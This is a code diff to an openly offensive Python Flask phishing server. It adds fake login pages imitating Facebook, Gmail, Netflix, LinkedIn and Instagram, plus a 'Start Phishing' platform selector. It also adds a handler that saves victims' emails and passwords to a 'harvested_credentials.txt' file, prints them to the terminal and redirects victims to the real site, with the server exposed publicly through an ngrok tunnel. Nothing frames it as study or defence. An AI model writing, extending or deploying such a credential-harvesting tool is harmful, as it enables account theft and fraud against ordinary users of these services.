@@ -9,76 +9,135 @@ from pyngrok import ngrok
 
 # Configuration
 CREDENTIALS_FILE = "harvested_credentials.txt"
-PHISHING_DOMAINS = {
-    "facebook": "facebook-login-secure",
-    "gmail": "gmail-login-secure",
-    "netflix": "netflix-login-secure",
-    "linkedin": "linkedin-login-secure",
-    "instagram": "instagram-login-secure",
-    "twitter": "twitter-login-secure",
-    "snapchat": "snapchat-login-secure",
-    "tiktok": "tiktok-login-secure",
-    "reddit": "reddit-login-secure",
-    "pinterest": "pinterest-login-secure"
+
+# Social Media Platforms Configuration
+PLATFORMS = {
+    "facebook": {
+        "name": "Facebook",
+        "url": "https://www.facebook.com/login/",
+        "template": """
+        <html>
+            <body>
+                <form action="/facebook" method="post">
+                    <input type="text" name="email" placeholder="Email or Phone">
+                    <input type="password" name="password" placeholder="Password">
+                    <button type="submit">Log In</button>
+                </form>
+            </body>
+        </html>
+        """
+    },
+    "gmail": {
+        "name": "Gmail",
+        "url": "https://accounts.google.com/signin/v2/identifier?service=mail&passive=true&rm=false&continue=https%3A%2F%2Fmail.google.com%2Fmail%2F&ss=1&scc=1&ltmpl=default&ltmplcache=2&emr=1#identifier",
+        "template": """
+        <html>
+            <body>
+                <form action="/gmail" method="post">
+                    <input type="text" name="email" placeholder="Email">
+                    <input type="password" name="password" placeholder="Password">
+                    <button type="submit">Sign In</button>
+                </form>
+            </body>
+        </html>
+        """
+    },
+    "netflix": {
+        "name": "Netflix",
+        "url": "https://www.netflix.com/login",
+        "template": """
+        <html>
+            <body>
+                <form action="/netflix" method="post">
+                    <input type="text" name="email" placeholder="Email">
+                    <input type="password" name="password" placeholder="Password">
+                    <button type="submit">Sign In</button>
+                </form>
+            </body>
+        </html>
+        """
+    },
+    "linkedin": {
+        "name": "LinkedIn",
+        "url": "https://www.linkedin.com/uas/login",
+        "template": """
+        <html>
+            <body>
+                <form action="/linkedin" method="post">
+                    <input type="text" name="email" placeholder="Email or Phone">
+                    <input type="password" name="password" placeholder="Password">
+                    <button type="submit">Sign In</button>
+                </form>
+            </body>
+        </html>
+        """
+    },
+    "instagram": {
+        "name": "Instagram",
+        "url": "https://www.instagram.com/accounts/login/",
+        "template": """
+        <html>
+            <body>
+                <form action="/instagram" method="post">
+                    <input type="text" name="username" placeholder="Phone number, username, or email">
+                    <input type="password" name="password" placeholder="Password">
+                    <button type="submit">Log In</button>
+                </form>
+            </body>
+        </html>
+        """
+    }
 }
 
 # Flask App
 app = Flask(__name__)
 
-# HTML Templates
-TEMPLATES = {
-    "facebook": """
-    <html>
-        <body>
-            <form action="/facebook" method="post">
-                <input type="text" name="email" placeholder="Email or Phone">
-                <input type="password" name="password" placeholder="Password">
-                <button type="submit">Log In</button>
-            </form>
-        </body>
-    </html>
-    """,
-    "gmail": """
-    <html>
-        <body>
-            <form action="/gmail" method="post">
-                <input type="text" name="email" placeholder="Email">
-                <input type="password" name="password" placeholder="Password">
-                <button type="submit">Sign In</button>
-            </form>
-        </body>
-    </html>
-    """,
-    # Add templates for other platforms
-}
-
-# Routes
+# Main Page with Platform Selection
 @app.route("/")
 def index():
-    return "Phishing Server Online"
+    platform_options = "\n".join(
+        f'<option value="{platform}">{PLATFORMS[platform]["name"]}</option>'
+        for platform in PLATFORMS
+    )
+    return f"""
+    <html>
+        <body>
+            <h2>Select a platform to phish:</h2>
+            <form action="/select_platform" method="post">
+                <select name="platform">
+                    {platform_options}
+                </select>
+                <button type="submit">Start Phishing</button>
+            </form>
+        </body>
+    </html>
+    """
 
-@app.route("/<platform>", methods=["GET"])
-def phishing_page(platform):
-    if platform in PHISHING_DOMAINS:
-        return render_template_string(TEMPLATES.get(platform, ""))
+# Platform Selection Handler
+@app.route("/select_platform", methods=["POST"])
+def select_platform():
+    platform = request.form.get("platform")
+    if platform in PLATFORMS:
+        return render_template_string(PLATFORMS[platform]["template"])
     return "Invalid Platform", 404
 
+# Credential Capture Handler
 @app.route("/<platform>", methods=["POST"])
 def capture_credentials(platform):
-    if platform in PHISHING_DOMAINS:
-        email = request.form.get("email")
+    if platform in PLATFORMS:
+        email = request.form.get("email") or request.form.get("username")
         password = request.form.get("password")
 
         if email and password:
             # Save credentials to file
             with open(CREDENTIALS_FILE, "a") as f:
-                f.write(f"{platform}:{email}:{password}\n")
+                f.write(f"{PLATFORMS[platform]['name']}:{email}:{password}\n")
 
             # Display in terminal
-            print(f"[+] Captured {platform} credentials - Email: {email}, Password: {password}")
+            print(f"[+] Captured {PLATFORMS[platform]['name']} credentials - Email: {email}, Password: {password}")
 
             # Redirect to real login page
-            return redirect(f"https://www.{platform}.com/login")
+            return redirect(PLATFORMS[platform]["url"])
     return "Invalid Platform", 404
 
 # Real-time credential display
@@ -99,7 +158,7 @@ def display_credentials():
 def setup_tunnel():
     # Try ngrok first
     try:
-        public_url = ngrok.connect(80).public_url
+        public_url = ngrok.connect(5000).public_url
         print(f"[*] Phishing server available at: {public_url}")
         return public_url
     except:
@@ -124,7 +183,7 @@ def main():
 
     if tunnel_url:
         # Start Flask app
-        app.run(host="0.0.0.0", port=80, debug=False)
+        app.run(host="0.0.0.0", port=5000, debug=False)
 
 if __name__ == "__main__":
     # Create credentials file if it doesn't exist
